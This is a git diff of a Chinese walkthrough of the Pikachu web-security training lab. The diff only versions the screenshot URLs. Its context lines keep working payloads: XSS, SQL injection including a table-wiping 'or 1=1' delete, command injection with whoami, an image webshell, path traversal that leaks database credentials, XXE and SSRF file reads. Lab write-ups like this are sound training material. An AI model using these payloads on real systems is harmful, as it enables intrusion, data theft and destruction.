@@ -78,7 +78,7 @@ categories:
 
 **第一个坑先记下来**：靶场目录叫 `pikachu-master`，不是 `pikachu`。GitHub 下载的 ZIP 解压后自带 `-master` 后缀，直接访问 `/pikachu/` 会吃 404——这个坑能劝退一半第一次搭的人。
 
-![Pikachu 首页](/images/pikachu-45/00-home.png)
+![Pikachu 首页](/images/pikachu-45/00-home.png?v=2)
 
 ### 1.2 为了通关做的环境改动
 
@@ -274,13 +274,13 @@ set_token();   // 第 63 行：页尾重新发一枚新 token
 | bf03 | `GET /inc/showvcode.php` 取一次票 → `POST /vul/burteforce/bf_server.php` | 从 `Set-Cookie: bf[vcode]=XXXX` 读走明文验证码，同一枚连用 2 次 | 第 1 次通过、**第 2 次仍通过**（不销毁 = 无限复用，且无需 OCR） |
 | bf04 | `POST /vul/burteforce/bf_token.php` | 3 次错误口令，第 4 次正确 | 3 次均"被拒"但无锁定；第 4 次 `login success` |
 
-![bf01 纯表单爆破](/images/pikachu-45/bf01-form.png)
+![bf01 纯表单爆破](/images/pikachu-45/bf01-form.png?v=2)
 
-![bf02 前端校验绕过 + 无锁定](/images/pikachu-45/bf02-client.png)
+![bf02 前端校验绕过 + 无锁定](/images/pikachu-45/bf02-client.png?v=2)
 
-![bf03 验证码可无限复用](/images/pikachu-45/bf03-vcode.png)
+![bf03 验证码可无限复用](/images/pikachu-45/bf03-vcode.png?v=2)
 
-![bf04 token 现取现用](/images/pikachu-45/bf04-token.png)
+![bf04 token 现取现用](/images/pikachu-45/bf04-token.png?v=2)
 
 #### 成因
 
@@ -420,23 +420,23 @@ $jsvar=$_GET['message'];
 | xss08 | `GET xss_04.php?message=';alert('xss04');//` | 闭合 JS 字符串 | 弹窗 `xss04` |
 | xss09 | `POST xss_blind.php`（意见反馈）→ 管理员登录 `xssblind/admin.php` | `<script>alert('blind-xss')</script>` | 管理员一开后台就弹窗（**盲打**，攻击者看不到执行现场） |
 
-![xss01 反射型 GET](/images/pikachu-45/xss01-get.png)
+![xss01 反射型 GET](/images/pikachu-45/xss01-get.png?v=2)
 
-![xss02 反射型 POST](/images/pikachu-45/xss02-post.png)
+![xss02 反射型 POST](/images/pikachu-45/xss02-post.png?v=2)
 
-![xss03 存储型：入库后刷新两次仍触发](/images/pikachu-45/xss03-stored.png)
+![xss03 存储型：入库后刷新两次仍触发](/images/pikachu-45/xss03-stored.png?v=2)
 
-![xss04 DOM 型](/images/pikachu-45/xss04-dom.png)
+![xss04 DOM 型](/images/pikachu-45/xss04-dom.png?v=2)
 
-![xss05 绕过黑名单：只删 script](/images/pikachu-45/xss05-01.png)
+![xss05 绕过黑名单：只删 script](/images/pikachu-45/xss05-01.png?v=2)
 
-![xss06 绕过 htmlspecialchars 缺 ENT_QUOTES](/images/pikachu-45/xss06-02.png)
+![xss06 绕过 htmlspecialchars 缺 ENT_QUOTES](/images/pikachu-45/xss06-02.png?v=2)
 
-![xss07 绕过 ENT_QUOTES：javascript 伪协议](/images/pikachu-45/xss07-03.png)
+![xss07 绕过 ENT_QUOTES：javascript 伪协议](/images/pikachu-45/xss07-03.png?v=2)
 
-![xss08 变量直出 script](/images/pikachu-45/xss08-04.png)
+![xss08 变量直出 script](/images/pikachu-45/xss08-04.png?v=2)
 
-![xss09 盲打 XSS](/images/pikachu-45/xss09-blind.png)
+![xss09 盲打 XSS](/images/pikachu-45/xss09-blind.png?v=2)
 
 #### 成因
 
@@ -545,11 +545,11 @@ if($_GET['sex']!=null && $_GET['phonenum']!=null && $_GET['add']!=null && $_GET[
 | csrf02 | 同上，打开 `csrf_post.html` | → **`boy / 88888888888 / POST-CSRF / hacker@evil.com`** |
 | csrf03 | 三步实证：①会话里从未生成过 token 时，不带 token 直接提交；②token 已存在时，不带 token 提交；③带正确 token 提交 | ①**成功**（`null == null` 为真，地址被改成 `NULL-TOKEN`）；②被拦，未生效；③成功（改成 `WITH-TOKEN`） |
 
-![csrf01 GET 型](/images/pikachu-45/csrf01-get.png)
+![csrf01 GET 型](/images/pikachu-45/csrf01-get.png?v=2)
 
-![csrf02 POST 型](/images/pikachu-45/csrf02-post.png)
+![csrf02 POST 型](/images/pikachu-45/csrf02-post.png?v=2)
 
-![csrf03 token：null==null 直通](/images/pikachu-45/csrf03-token.png)
+![csrf03 token：null==null 直通](/images/pikachu-45/csrf03-token.png?v=2)
 
 #### 成因
 
@@ -672,29 +672,29 @@ $query="delete from message where id={$_GET['id']}";
 | sqli10 | `POST /vul/sqli/sqli_widebyte.php`（**原始字节**） | `name=%DF%27 union select concat(0x494E4A2D,user()),database()%23`（`%DF%27` = 字节 `0xDF 0x27`） | 回显 `INJ-`：`0xDF` 把反斜杠吃掉，单引号被"救活" |
 | sqli11 | `GET /vul/sqli/sqli_del.php` | `id=1 or 1=1` | `message` 表 **3 条 → 0 条**（整表被删） |
 
-![sqli01 数字型](/images/pikachu-45/sqli01-id.png)
+![sqli01 数字型](/images/pikachu-45/sqli01-id.png?v=2)
 
-![sqli02 字符型](/images/pikachu-45/sqli02-str.png)
+![sqli02 字符型](/images/pikachu-45/sqli02-str.png?v=2)
 
-![sqli03 搜索型（顺带一个 XSS）](/images/pikachu-45/sqli03-search.png)
+![sqli03 搜索型（顺带一个 XSS）](/images/pikachu-45/sqli03-search.png?v=2)
 
-![sqli04 xx 型](/images/pikachu-45/sqli04-x.png)
+![sqli04 xx 型](/images/pikachu-45/sqli04-x.png?v=2)
 
-![sqli05 注册处 insert 注入](/images/pikachu-45/sqli05-reg.png)
+![sqli05 注册处 insert 注入](/images/pikachu-45/sqli05-reg.png?v=2)
 
-![sqli06 对照组：登录处已 escape](/images/pikachu-45/sqli06-login-escaped.png)
+![sqli06 对照组：登录处已 escape](/images/pikachu-45/sqli06-login-escaped.png?v=2)
 
-![sqli07 布尔盲注（真条件有回显）](/images/pikachu-45/sqli07-blind-b-true.png)
+![sqli07 布尔盲注（真条件有回显）](/images/pikachu-45/sqli07-blind-b-true.png?v=2)
 
-![sqli07 布尔盲注（假条件无回显）](/images/pikachu-45/sqli07-blind-b.png)
+![sqli07 布尔盲注（假条件无回显）](/images/pikachu-45/sqli07-blind-b.png?v=2)
 
-![sqli08 时间盲注 sleep(3)](/images/pikachu-45/sqli08-blind-t.png)
+![sqli08 时间盲注 sleep(3)](/images/pikachu-45/sqli08-blind-t.png?v=2)
 
-![sqli09 HTTP 头注入](/images/pikachu-45/sqli09-header.png)
+![sqli09 HTTP 头注入](/images/pikachu-45/sqli09-header.png?v=2)
 
-![sqli10 宽字节注入](/images/pikachu-45/sqli10-widebyte.png)
+![sqli10 宽字节注入](/images/pikachu-45/sqli10-widebyte.png?v=2)
 
-![sqli11 删除注入：3 条变 0 条](/images/pikachu-45/sqli11-del.png)
+![sqli11 删除注入：3 条变 0 条](/images/pikachu-45/sqli11-del.png?v=2)
 
 #### 成因
 
@@ -788,9 +788,9 @@ if(@!eval($_POST['txt'])){
 | rce01 | `POST /vul/rce/rce_ping.php` | `ipaddress=127.0.0.1 \| whoami & hostname&submit=submit` | 回显 `Lu`、`LAPTOP-NHG103A6`（命令分隔符 `\|` 生效） |
 | rce02 | `POST /vul/rce/rce_eval.php` | `txt=echo "PIKA-EVAL-OK:"; system("whoami");&submit=提交` | 回显 `PIKA-EVAL-OK:Lu`（我写的 PHP 被真的执行了） |
 
-![rce01 命令注入](/images/pikachu-45/rce01-ping.png)
+![rce01 命令注入](/images/pikachu-45/rce01-ping.png?v=2)
 
-![rce02 代码执行 eval](/images/pikachu-45/rce02-eval.png)
+![rce02 代码执行 eval](/images/pikachu-45/rce02-eval.png?v=2)
 
 #### 成因
 
@@ -866,9 +866,9 @@ include "$filename";//变量传进来直接包含,没做任何的安全限制
 <?php echo "REMOTE-INCLUDE-OK:" . php_uname('n') . "|" . __FILE__; ?>
 ```
 
-![fi01 本地文件包含读到 win.ini](/images/pikachu-45/fi01-local.png)
+![fi01 本地文件包含读到 win.ini](/images/pikachu-45/fi01-local.png?v=2)
 
-![fi02 远程文件包含执行远程代码](/images/pikachu-45/fi02-remote.png)
+![fi02 远程文件包含执行远程代码](/images/pikachu-45/fi02-remote.png?v=2)
 
 #### 成因
 
@@ -943,9 +943,9 @@ Header("Content-Disposition: attachment; filename=".basename($file_path));  // �
 | dl01 | `GET /vul/unsafedownload/execdownload.php?filename=../../../../../../pika_secret.txt` | 穿越到**站点根之外** | HTTP 200，20 字节，内容 `PIKA-FILEREAD-MARKER`（这是我放在 `C:\` 下、只有本机才有的标记） |
 | dl02 | `GET /vul/unsafedownload/execdownload.php?filename=../../../inc/config.inc.php` | 下载到下层配置 | 697 字节，`DBUSER`/`DBPW` 明文（`root`/`root`）——数据库凭据直接泄露 |
 
-![dl01 路径穿越到站点根之外](/images/pikachu-45/dl01-traversal.png)
+![dl01 路径穿越到站点根之外](/images/pikachu-45/dl01-traversal.png?v=2)
 
-![dl02 下载到数据库配置](/images/pikachu-45/dl02-config.png)
+![dl02 下载到数据库配置](/images/pikachu-45/dl02-config.png?v=2)
 
 #### 成因
 
@@ -1028,11 +1028,11 @@ $new_filename=str_replace('.','',uniqid(mt_rand(100000,999999),true)); // :157 �
 | up02 | `POST /vul/unsafeupload/servercheck.php` | 用 `DataTransfer` 构造 `File(..., {type:'image/png'})`，文件名仍叫 `s2.php` | 落地 `uploads/s2.php`，回显 `UPLOAD-MIME-BYPASS-OK:Lu`（MIME 是客户端说的） |
 | up03 | `POST /vul/unsafeupload/getimagesize.php` → 再 `GET fi_local.php` 包含它 | 真实 JPEG + 尾部追加 `<?php echo 'IMG-SHELL-OK:' . shell_exec('whoami'); ?>`（`img_shell.jpg`，688 字节） | 过 `getimagesize()`，落地 `uploads/2026/11/26/xxx.jpg`；被 `fi_local.php` 包含后回显 `IMG-SHELL-OK`（**getshell**） |
 
-![up01 客户端校验形同虚设](/images/pikachu-45/up01-client.png)
+![up01 客户端校验形同虚设](/images/pikachu-45/up01-client.png?v=2)
 
-![up02 伪造 Content-Type 绕过 MIME 校验](/images/pikachu-45/up02-server.png)
+![up02 伪造 Content-Type 绕过 MIME 校验](/images/pikachu-45/up02-server.png?v=2)
 
-![up03 图片马 + 文件包含 getshell](/images/pikachu-45/up03-getimagesize.png)
+![up03 图片马 + 文件包含 getshell](/images/pikachu-45/up03-getimagesize.png?v=2)
 
 #### 成因
 
@@ -1127,9 +1127,9 @@ if($insert){
 | op1 | 以 `vince/123456` 登录 → `GET /vul/overpermission/op1/op1_mem.php?username=kobe&submit=submit` | 把 `username` 换成别人的 | 页面回显 kobe 的**手机号、地址、邮箱**——我是 vince，却在看 kobe 的资料 |
 | op2 | 以 `pikachu/000000`（**level=2 普通用户**）登录 → `POST /vul/overpermission/op2/op2_admin_edit.php` | `username=hacker34&password=123456&sex=boy&phonenum=13700000000&email=h@evil.com&address=nowhere&submit=submit` | 数据库真的多出 `hacker34 / h@evil.com`——**普通用户成功创建了管理员账号** |
 
-![op1 水平越权：vince 看 kobe 的资料](/images/pikachu-45/op1-horizontal.png)
+![op1 水平越权：vince 看 kobe 的资料](/images/pikachu-45/op1-horizontal.png?v=2)
 
-![op2 垂直越权：level=2 建出管理员账号](/images/pikachu-45/op2-vertical.png)
+![op2 垂直越权：level=2 建出管理员账号](/images/pikachu-45/op2-vertical.png?v=2)
 
 #### 成因
 
@@ -1208,7 +1208,7 @@ require "soup/$filename";
 |---|---|---|---|
 | dir01 | `GET /vul/dir/dir_list.php?title=../../../../Windows/win.ini` | 目录穿越 | 页面回显 win.ini 内容（`[fonts]`、`for 16-bit app support`）——`require` 把系统文件当 PHP 载入了 |
 
-![dir01 目录遍历 require 读 win.ini](/images/pikachu-45/dir01.png)
+![dir01 目录遍历 require 读 win.ini](/images/pikachu-45/dir01.png?v=2)
 
 #### 成因
 
@@ -1271,7 +1271,7 @@ display_errors = On    ; 报错直接回显路径、SQL 语句、函数调用栈
 
 `e10adc3949ba59abbe56e057f20f883e` 就是 `md5('123456')`——**加盐都没有，直接反查彩虹表。**
 
-![leak01 口令 MD5 进 Cookie](/images/pikachu-45/leak01-cookie.png)
+![leak01 口令 MD5 进 Cookie](/images/pikachu-45/leak01-cookie.png?v=2)
 
 #### 成因
 
@@ -1361,7 +1361,7 @@ if(isset($_POST['o'])){
 
 （注意 `s:31`：字符串长度必须精确等于内容字节数，写错了对象就构造不出来。这是手写序列化最常见的失败点。）
 
-![unser01 反序列化触发 XSS](/images/pikachu-45/unser01.png)
+![unser01 反序列化触发 XSS](/images/pikachu-45/unser01.png?v=2)
 
 #### 成因
 
@@ -1427,7 +1427,7 @@ $data = @simplexml_load_string($xml,'SimpleXMLElement',LIBXML_NOENT);
 <foo>&xxe;</foo>
 ```
 
-![xxe01 读服务器文件](/images/pikachu-45/xxe01-file.png)
+![xxe01 读服务器文件](/images/pikachu-45/xxe01-file.png?v=2)
 
 #### 成因
 
@@ -1485,7 +1485,7 @@ header("location:{$url}");          // $url 直接来自 $_GET
 |---|---|---|---|
 | redir01 | `GET /vul/urlredirect/urlredirect.php?url=http://127.0.0.1:8081/landing.html` | 外部地址 | 浏览器 302 跳走，最终 URL 变成 `http://127.0.0.1:8081/landing.html`（我自己的钓鱼落地页） |
 
-![redir01 跳转到攻击者页面](/images/pikachu-45/redir01-open.png)
+![redir01 跳转到攻击者页面](/images/pikachu-45/redir01-open.png?v=2)
 
 #### 成因
 
@@ -1545,9 +1545,9 @@ $str = file_get_contents($filename);   // 同一个问题，换个函数
 | ssrf01 | `GET /vul/ssrf/ssrf_curl.php?url=file:///C:/Windows/win.ini` | `file://` 伪协议 | 回显 win.ini 内容——**curl 支持 file://，于是 SSRF 直接降级成任意文件读取** |
 | ssrf02 | `GET /vul/ssrf/ssrf_fgc.php?file=php://filter/read=convert.base64-encode/resource=ssrf.php` | `php://filter` | 回显 `PD9waHA...`（`<?php` 的 base64）——**读到了自己的源码** |
 
-![ssrf01 curl file:// 读本地文件](/images/pikachu-45/ssrf01-curl.png)
+![ssrf01 curl file:// 读本地文件](/images/pikachu-45/ssrf01-curl.png?v=2)
 
-![ssrf02 php://filter 读源码](/images/pikachu-45/ssrf02-fgc.png)
+![ssrf02 php://filter 读源码](/images/pikachu-45/ssrf02-fgc.png?v=2)
 
 #### 成因
 
